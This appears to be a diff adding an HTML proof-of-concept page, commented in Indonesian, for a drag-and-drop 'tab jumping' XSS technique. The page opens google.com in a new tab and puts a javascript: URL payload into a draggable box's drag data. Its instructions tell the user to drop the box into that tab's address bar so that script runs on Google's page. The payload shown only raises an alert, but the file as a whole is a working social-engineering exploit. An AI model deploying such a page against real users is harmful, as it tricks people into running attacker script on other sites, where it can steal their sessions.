@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>XSS Drag 1Exploit - Tab Jumping</title>
+</head>
+<body>
+
+<h2>Step 1: Klik tombol untuk membuka Google di tab baru</h2>
+<button id="openGoogleBtn">Buka Google (Tab Korban)</button>
+
+<h2>Step 2: Drag teks di bawah ke ADDRESS BAR tab Google</h2>
+<div id="dragSource" draggable="true" style="display:inline-block; padding:10px; background:red; color:white; cursor:grab;">
+    DRAG INI KE ADDRESS BAR GOOGLE
+</div>
+
+<div id="status" style="margin-top:20px; font-family:monospace;"></div>
+
+<script>
+var googleTab = null;
+var statusDiv = document.getElementById('status');
+
+function log(msg) {
+    statusDiv.innerHTML += new Date().toLocaleTimeString() + ' - ' + msg + '<br>';
+}
+
+// Payload XSS - alert(1) di konteks Google tab
+var XSS_PAYLOAD = "javascript:alert('XSS from drag! Current URL: ' + location.href);";
+
+// Setup drag element
+var dragEl = document.getElementById('dragSource');
+
+dragEl.addEventListener('dragstart', function(e) {
+    // Set data yang akan di-drop
+    e.dataTransfer.setData('text/plain', XSS_PAYLOAD);
+    e.dataTransfer.effectAllowed = 'copy';
+    log('Drag started - payload: ' + XSS_PAYLOAD);
+});
+
+dragEl.addEventListener('dragend', function(e) {
+    log('Drag ended - jika di-drop ke address bar, alert akan muncul di Google tab');
+});
+
+// Buka Google tab
+document.getElementById('openGoogleBtn').onclick = function() {
+    if (googleTab && !googleTab.closed) {
+        googleTab.focus();
+        log('Google tab sudah terbuka, fokus ke tab tersebut');
+    } else {
+        googleTab = window.open('https://www.google.com', '_blank');
+        log('Google tab dibuka: ' + (googleTab ? 'berhasil' : 'diblokir popup'));
+    }
+};
+
+// Informasi tambahan untuk tester
+log('=== INSTRUKSI TESTING ===');
+log('1. Klik tombol untuk buka Google tab');
+log('2. Drag kotak MERAH ke address bar tab Google');
+log('3. Lepas (drop) di address bar tersebut');
+log('4. Jika vulnerable, alert akan muncul di halaman Google');
+log('========================');
+log('Payload: ' + XSS_PAYLOAD);
+</script>
+
+</body>
+</html>
